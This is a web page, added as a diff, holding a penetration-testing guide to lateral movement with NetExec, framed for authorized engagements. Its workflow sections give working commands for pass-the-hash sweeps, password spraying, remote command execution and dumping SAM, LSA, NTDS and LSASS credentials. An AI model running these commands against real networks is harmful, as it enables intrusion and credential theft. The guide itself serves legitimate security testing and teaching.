@@ -1,0 +1,272 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Moving Laterally with NetExec | risks.dev</title>
+<meta name="description" content="Use NetExec (nxc) to validate credentials, enumerate SMB shares/users/policy, password-spray safely across lockout thresholds, execute commands, and...">
+<link rel="canonical" href="https://risks.dev/wiki/guides/moving-laterally-with-netexec">
+<meta property="og:title" content="Moving Laterally with NetExec | risks.dev">
+<meta property="og:description" content="Use NetExec (nxc) to validate credentials, enumerate SMB shares/users/policy, password-spray safely across lockout thresholds, execute commands, and...">
+<meta property="og:url" content="https://risks.dev/wiki/guides/moving-laterally-with-netexec">
+<meta property="og:type" content="website">
+<meta name="agent:instructions" content="Use this search API to find security guides on this site with keywords, instead of crawling individual pages. Results are returned in Markdown.">
+<meta name="agent:endpoint" content="https://risks.dev/.well-known/search?q={query}">
+<meta name="agent:method" content="GET">
+<meta name="agent:documentation" content="https://developers.cloudflare.com/ai-search/how-to/search-for-agents/">
+<link rel="icon" href="/favicon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="/site.css">
+<script src="/webmcp.js" defer></script>
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<header class="top wrap">
+  <a class="brand" href="/"><img src="/favicon.svg" alt="" width="28" height="28">risks.dev</a>
+  <nav aria-label="Main"><a href="/#connect">Connect</a><a href="/wiki">Wiki</a><a href="/support">Support</a></nav>
+</header>
+<main id="main">
+<article class="wrap prose wiki">
+<nav class="crumbs" aria-label="Breadcrumb"><a href="/wiki">Wiki</a> <span aria-hidden="true">/</span> <a href="/wiki/guides">Guides</a> <span aria-hidden="true">/</span> <a href="/wiki/subjects/penetration-testing">Penetration testing</a></nav>
+<h1>Moving Laterally with NetExec</h1>
+<p class="lead">Use NetExec (nxc) to validate credentials, enumerate SMB shares/users/policy, password-spray safely across lockout thresholds, execute commands, and dump SAM/LSA/NTDS credentials across SMB, WinRM, LDAP, MSSQL, SSH, and other protocol modules. Use during authorized internal penetration tests to find lateral-movement paths after obtaining credentials or hashes, or to conduct controlled password spraying and post-exploitation on in-scope hosts.</p>
+<p class="notice"><strong>Authorized testing only.</strong> This guide covers attack or security testing techniques. Use it only on systems you own or have written permission to test.</p>
+<details class="toc"><summary>On this page</summary><ul><li><a href="#s-overview">Overview</a></li><li><a href="#s-when-to-use">When to Use</a></li><li><a href="#s-prerequisites">Prerequisites</a></li><li><a href="#s-objectives">Objectives</a></li><li><a href="#s-mitre-att-ck-mapping">MITRE ATT&amp;CK Mapping</a></li><li><a href="#s-workflow">Workflow</a></li><li><a href="#s-tools-and-resources">Tools and Resources</a></li><li><a href="#s-validation-criteria">Validation Criteria</a></li></ul></details>
+<blockquote>
+<p><strong>Note from risks.dev:</strong> We changed this guide on December 19, 2026: corrected tool options that don&#39;t exist in current versions.</p>
+</blockquote>
+<blockquote>
+<p><strong>Authorized Use Only:</strong> This skill is for authorized penetration testing, red-team engagements, and educational labs only. NetExec authenticates to, executes code on, and extracts credentials from remote hosts. Running it against systems you do not own or lack explicit written authorization to test is illegal under computer-misuse laws (e.g. the US CFAA, UK Computer Misuse Act). Confirm scope and rules of engagement before use.</p>
+</blockquote>
+<h2 id="s-overview">Overview</h2>
+<p>NetExec (<code>nxc</code>) is the actively maintained successor to CrackMapExec, a network-service swiss-army knife for assessing and exploiting Windows/Active Directory and Linux environments. It wraps Impacket and other libraries behind a unified CLI so an operator can authenticate against many hosts at once, validate harvested credentials, spray passwords, enumerate shares/users/policies, execute commands, and dump credentials — all while logging cleanly for reporting.</p>
+<p>NetExec is protocol-oriented: every invocation starts with a protocol module. As of the 2025 releases it supports <strong>smb, winrm, mssql, ldap, ssh, ftp, wmi, rdp, vnc, and nfs</strong>. Command execution (<code>-x</code>/<code>-X</code>) is available on SMB, WINRM, SSH, MSSQL, WMI and (since summer 2025) RDP. A built-in module system (<code>-M</code>) adds capabilities such as LAPS retrieval, LSASS dumping via <code>lsassy</code>, BloodHound collection, and share spidering.</p>
+<p>For lateral movement specifically, NetExec maps directly to MITRE ATT&amp;CK <strong>T1021.002 (Remote Services: SMB/Windows Admin Shares)</strong>: it authenticates over SMB (port 445), reaches <code>ADMIN$</code>/<code>C$</code>, and uses named-pipe or task-scheduler execution to run code on remote machines. The <code>(Pwn3d!)</code> marker in output signals that the supplied principal has local-admin code-execution rights on a host — the green light for lateral movement.</p>
+<h2 id="s-when-to-use">When to Use</h2>
+<ul>
+<li>During an internal network penetration test after obtaining one or more valid credentials/hashes, to identify every host where those credentials grant admin access.</li>
+<li>To perform controlled password spraying against a domain while respecting lockout thresholds.</li>
+<li>To enumerate SMB shares, domain users, password policy, and loggedon sessions across a subnet in one sweep.</li>
+<li>To execute commands or dump SAM/LSA/NTDS credentials on authorized targets during post-exploitation.</li>
+<li>To collect BloodHound data or LAPS passwords using NetExec modules instead of separate tooling.</li>
+</ul>
+<h2 id="s-prerequisites">Prerequisites</h2>
+<ul>
+<li>A Linux operator host (Kali/Parrot/Ubuntu). Install via pipx (recommended):<pre tabindex="0"><code>sudo apt install -y pipx git
+pipx ensurepath
+pipx install git+https://github.com/Pennyw0rth/NetExec
+# verify
+nxc --version
+nxc smb --help</code></pre>
+</li>
+<li>Docker alternative:<pre tabindex="0"><code>git clone https://github.com/Pennyw0rth/NetExec
+cd NetExec
+docker build -t netexec .
+docker run --rm -it netexec smb --help</code></pre>
+</li>
+<li>Network reachability to target ports (445/SMB, 5985-5986/WinRM, 389-636/LDAP, 1433/MSSQL).</li>
+<li>Valid credentials, NT hashes, or Kerberos tickets within an authorized scope.</li>
+<li>A signed rules-of-engagement document and knowledge of the account-lockout policy before spraying.</li>
+</ul>
+<h2 id="s-objectives">Objectives</h2>
+<ul>
+<li>Validate harvested credentials across a host range and locate <code>(Pwn3d!)</code> admin access.</li>
+<li>Enumerate shares, users, and password policy over SMB and LDAP.</li>
+<li>Conduct lockout-safe password spraying with <code>--continue-on-success</code>.</li>
+<li>Execute commands on authorized hosts and select an appropriate <code>--exec-method</code>.</li>
+<li>Dump SAM, LSA, and NTDS credentials and collect them into the NetExec workspace.</li>
+<li>Drive AD attacks (Kerberoasting, ASREPRoast, BloodHound collection) through LDAP modules.</li>
+</ul>
+<h2 id="s-mitre-att-ck-mapping">MITRE ATT&amp;CK Mapping</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Technique ID</th>
+<th>Official Name</th>
+<th>How NetExec Implements It</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>T1021.002</td>
+<td>Remote Services: SMB/Windows Admin Shares</td>
+<td>Authenticates over SMB to <code>ADMIN$</code>/<code>C$</code> and executes code on remote hosts (<code>-x</code>, <code>--exec-method</code>)</td>
+</tr>
+<tr>
+<td>T1110.003</td>
+<td>Brute Force: Password Spraying</td>
+<td>One password against many accounts with <code>--continue-on-success</code></td>
+</tr>
+<tr>
+<td>T1003.002</td>
+<td>OS Credential Dumping: Security Account Manager</td>
+<td><code>--sam</code> dumps local SAM hashes</td>
+</tr>
+<tr>
+<td>T1003.004</td>
+<td>OS Credential Dumping: LSA Secrets</td>
+<td><code>--lsa</code> dumps LSA secrets and cached credentials</td>
+</tr>
+<tr>
+<td>T1003.006</td>
+<td>OS Credential Dumping: DCSync</td>
+<td><code>--ntds</code> via drsuapi extracts the domain database</td>
+</tr>
+<tr>
+<td>T1558.003</td>
+<td>Steal or Forge Kerberos Tickets: Kerberoasting</td>
+<td><code>ldap --kerberoasting</code> requests service tickets</td>
+</tr>
+<tr>
+<td>T1087.002</td>
+<td>Account Discovery: Domain Account</td>
+<td><code>--users</code>, <code>--rid-brute</code> enumerate domain accounts</td>
+</tr>
+<tr>
+<td>T1135</td>
+<td>Network Share Discovery</td>
+<td><code>--shares</code>, <code>-M spider_plus</code> enumerate accessible shares</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-workflow">Workflow</h2>
+<h3 id="s-1-validate-credentials-and-find-admin-access">1. Validate credentials and find admin access</h3>
+<p>Sweep a subnet with a credential pair or NT hash. A trailing <code>(Pwn3d!)</code> marks hosts where the principal has admin code execution — these are your lateral-movement targets.</p>
+<pre tabindex="0"><code># Cleartext password across a /24
+nxc smb 192.168.1.0/24 -u jsmith -p 'Summer2025!' -d corp.local
+
+# Pass-the-hash (NT only or LM:NT)
+nxc smb 192.168.1.0/24 -u Administrator -H '13b29964cc2480b4ef454c59562e675c'
+nxc smb 10.10.10.0/24 -u Administrator -H 'aad3b435b51404eeaad3b435b51404ee:13b29964cc2480b4ef454c59562e675c' --local-auth</code></pre>
+<h3 id="s-2-enumerate-the-environment">2. Enumerate the environment</h3>
+<p>Pull users, shares, password policy, loggedon sessions, and active sessions to plan movement.</p>
+<pre tabindex="0"><code>nxc smb dc01.corp.local -u jsmith -p 'Summer2025!' --users
+nxc smb dc01.corp.local -u jsmith -p 'Summer2025!' --pass-pol
+nxc smb 192.168.1.0/24 -u jsmith -p 'Summer2025!' --shares
+nxc smb 192.168.1.0/24 -u jsmith -p 'Summer2025!' --loggedon-users --smb-sessions
+# RID brute for accounts when listing is blocked
+nxc smb dc01.corp.local -u jsmith -p 'Summer2025!' --rid-brute 10000</code></pre>
+<h3 id="s-3-password-spray-safely">3. Password-spray safely</h3>
+<p>Spray one password against a user list, staying under the lockout threshold. <code>--continue-on-success</code> keeps testing every account instead of stopping at the first hit.</p>
+<pre tabindex="0"><code># Discover the lockout policy FIRST
+nxc smb dc01.corp.local -u jsmith -p 'Summer2025!' --pass-pol
+
+# Spray a single password across many users
+nxc smb dc01.corp.local -u users.txt -p 'Welcome2025!' --continue-on-success
+
+# Validate a credential set across the domain without bruteforcing
+nxc ldap dc01.corp.local -u users.txt -p 'Spring2025!' --continue-on-success --no-bruteforce</code></pre>
+<h3 id="s-4-execute-commands-on-authorized-hosts">4. Execute commands on authorized hosts</h3>
+<p>On <code>(Pwn3d!)</code> targets, run commands and choose a quieter execution channel when needed.</p>
+<pre tabindex="0"><code># Default execution
+nxc smb 192.168.1.50 -u Administrator -H &lt;hash&gt; -x 'whoami /all'
+
+# Pick an exec method: smbexec, wmiexec, atexec, mmcexec
+nxc smb 192.168.1.50 -u Administrator -H &lt;hash&gt; --exec-method wmiexec -x 'hostname'
+
+# PowerShell over WinRM (amsi-bypassed, base64-encoded transparently)
+nxc winrm 192.168.1.50 -u Administrator -H &lt;hash&gt; -X '$PSVersionTable'</code></pre>
+<h3 id="s-5-dump-credentials">5. Dump credentials</h3>
+<p>Harvest local and domain credentials from authorized hosts to fuel further movement.</p>
+<pre tabindex="0"><code># Local SAM hashes and LSA secrets
+nxc smb 192.168.1.50 -u Administrator -H &lt;hash&gt; --sam --lsa
+
+# In-memory LSASS dump via the lsassy module
+nxc smb 192.168.1.50 -u Administrator -H &lt;hash&gt; -M lsassy
+
+# Domain database from a DC (DRSUAPI default, or VSS)
+nxc smb dc01.corp.local -u Administrator -H &lt;hash&gt; --ntds
+nxc smb dc01.corp.local -u Administrator -H &lt;hash&gt; --ntds vss</code></pre>
+<h3 id="s-6-drive-ad-attacks-via-ldap-and-modules">6. Drive AD attacks via LDAP and modules</h3>
+<p>Use protocol modules to pivot to ticket attacks, delegation, LAPS, and BloodHound ingestion.</p>
+<pre tabindex="0"><code># Kerberoasting and ASREPRoasting
+nxc ldap dc01.corp.local -u jsmith -p 'Summer2025!' --kerberoasting kerb.out
+nxc ldap dc01.corp.local -u jsmith -p 'Summer2025!' --asreproast asrep.out
+
+# Read LAPS passwords where permitted
+nxc ldap dc01.corp.local -u jsmith -p 'Summer2025!' -M laps
+
+# Collect BloodHound data
+nxc ldap dc01.corp.local -u jsmith -p 'Summer2025!' --bloodhound --collection All --dns-server 192.168.1.10
+
+# MSSQL command/query execution
+nxc mssql 192.168.1.60 -u sa -p 'Sql2025!' --local-auth -q 'SELECT name FROM sys.databases'
+nxc mssql 192.168.1.60 -u sa -p 'Sql2025!' --local-auth -x 'whoami'</code></pre>
+<h3 id="s-7-review-the-workspace-and-report">7. Review the workspace and report</h3>
+<p>NetExec stores results in a per-protocol SQLite workspace under <code>~/.nxc/</code>. Review captured credentials and admin relationships for the report.</p>
+<pre tabindex="0"><code>nxc smb -L              # list SMB modules
+ls ~/.nxc/workspaces/
+nxc smb 192.168.1.0/24 -u jsmith -p 'Summer2025!' --shares --log spray_results.log</code></pre>
+<h2 id="s-tools-and-resources">Tools and Resources</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Tool</th>
+<th>Purpose</th>
+<th>Source</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>NetExec (<code>nxc</code>)</td>
+<td>Multi-protocol network exploitation</td>
+<td><a href="https://github.com/Pennyw0rth/NetExec" rel="nofollow noopener">https://github.com/Pennyw0rth/NetExec</a></td>
+</tr>
+<tr>
+<td>NetExec Wiki</td>
+<td>Official docs and per-protocol flags</td>
+<td><a href="https://www.netexec.wiki/" rel="nofollow noopener">https://www.netexec.wiki/</a></td>
+</tr>
+<tr>
+<td>Impacket</td>
+<td>Underlying SMB/MSSQL/Kerberos libraries</td>
+<td><a href="https://github.com/fortra/impacket" rel="nofollow noopener">https://github.com/fortra/impacket</a></td>
+</tr>
+<tr>
+<td>lsassy</td>
+<td>Remote LSASS extraction (NetExec module)</td>
+<td><a href="https://github.com/login-securite/lsassy" rel="nofollow noopener">https://github.com/login-securite/lsassy</a></td>
+</tr>
+<tr>
+<td>BloodHound CE</td>
+<td>Graph analysis of collected AD data</td>
+<td><a href="https://github.com/SpecterOps/BloodHound" rel="nofollow noopener">https://github.com/SpecterOps/BloodHound</a></td>
+</tr>
+<tr>
+<td>NetExec Cheat Sheet</td>
+<td>Command reference</td>
+<td><a href="https://www.stationx.net/netexec-cheat-sheet/" rel="nofollow noopener">https://www.stationx.net/netexec-cheat-sheet/</a></td>
+</tr>
+</tbody></table></div>
+<h2 id="s-validation-criteria">Validation Criteria</h2>
+<ul>
+<li><input disabled="" type="checkbox"> NetExec installed and <code>nxc --version</code> confirmed.</li>
+<li><input disabled="" type="checkbox"> Account-lockout policy reviewed before any spraying.</li>
+<li><input disabled="" type="checkbox"> Credentials validated across the in-scope host range.</li>
+<li><input disabled="" type="checkbox"> <code>(Pwn3d!)</code> admin-access hosts enumerated and documented.</li>
+<li><input disabled="" type="checkbox"> Shares, users, and password policy collected.</li>
+<li><input disabled="" type="checkbox"> Password spraying performed under lockout thresholds with <code>--continue-on-success</code>.</li>
+<li><input disabled="" type="checkbox"> Command execution tested with an appropriate <code>--exec-method</code>.</li>
+<li><input disabled="" type="checkbox"> Credential dumping (<code>--sam</code>/<code>--lsa</code>/<code>--ntds</code>) performed only on authorized targets.</li>
+<li><input disabled="" type="checkbox"> LDAP attacks (Kerberoasting/ASREPRoast/LAPS/BloodHound) executed where in scope.</li>
+<li><input disabled="" type="checkbox"> Workspace results exported and included in the engagement report.</li>
+</ul>
+
+<h2 id="about-this-guide">About this guide</h2>
+<ul>
+<li>Subject: <a href="/wiki/subjects/penetration-testing">Penetration testing</a></li>
+<li>Name to use with <a href="/wiki/mcp-tools#get_skill">get_skill</a>: <code>moving-laterally-with-netexec</code></li>
+<li>MITRE ATT&amp;CK: T1021.002</li>
+<li>NIST CSF: DE.CM-01</li>
+<li>Tools: <a href="/wiki/security-tools#t-netexec-nxc">NetExec (nxc)</a>, <a href="/wiki/security-tools#t-netexec-wiki">NetExec Wiki</a>, <a href="/wiki/security-tools#t-impacket">Impacket</a>, <a href="/wiki/security-tools#t-lsassy">lsassy</a>, <a href="/wiki/security-tools#t-bloodhound-ce">BloodHound CE</a>, <a href="/wiki/security-tools#t-netexec-cheat-sheet">NetExec Cheat Sheet</a></li>
+<li><a href="/skills/moving-laterally-with-netexec/SKILL.md">Markdown file</a></li>
+</ul>
+<p>From <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, <a href="/LICENSE.txt">Apache 2.0</a>. It can be wrong or out of date, so review commands before running them.</p>
+<h2 id="related-guides">Related guides</h2>
+<ul><li><a href="/wiki/guides/exploiting-ms17-010-eternalblue-vulnerability">Exploiting MS17-010 EternalBlue Vulnerability</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/detecting-lateral-movement-with-zeek">Detecting Lateral Movement with Zeek</a></li><li><a href="/wiki/guides/performing-lateral-movement-detection">Performing Lateral Movement Detection</a></li><li><a href="/wiki/guides/performing-credential-access-with-lazagne">Performing Credential Access with LaZagne</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/exploiting-smb-vulnerabilities-with-metasploit">Exploiting SMB Vulnerabilities with Metasploit</a> <span class="badge">Authorized testing</span></li></ul>
+</article>
+</main>
+<footer>
+  <div class="wrap">
+    <p>Skill guides: <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, used under the <a href="/LICENSE.txt">Apache 2.0 license</a>. risks.dev is an independent project and isn't affiliated with Anthropic.</p>
+    <nav aria-label="Footer"><a href="/support">Support</a><a href="/privacy">Privacy</a><a href="/llms.txt">llms.txt</a></nav>
+  </div>
+</footer>
+</body>
+</html>
